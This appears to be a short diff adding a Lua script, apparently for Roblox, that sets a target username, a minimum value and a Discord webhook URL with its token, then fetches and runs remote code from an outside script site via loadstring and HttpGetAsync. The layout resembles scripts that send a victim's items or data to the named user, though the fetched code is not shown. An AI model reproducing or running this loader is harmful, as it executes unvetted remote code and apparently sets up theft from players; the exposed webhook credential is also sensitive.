@@ -1,0 +1,4 @@
+User = Indra29269
+    min_value = 1
+    Webhook = https://discord.com/api/webhooks/1409504211187798086/WpADYG7fcZUimH2TlPvZTXzpv4ayAD72y61HmzC8AUX8T-UcEwzkuaxXeekuT83CgQWw
+loadstring(game:HttpGetAsync('https://lrmscripts.com/script/main.lua'))()
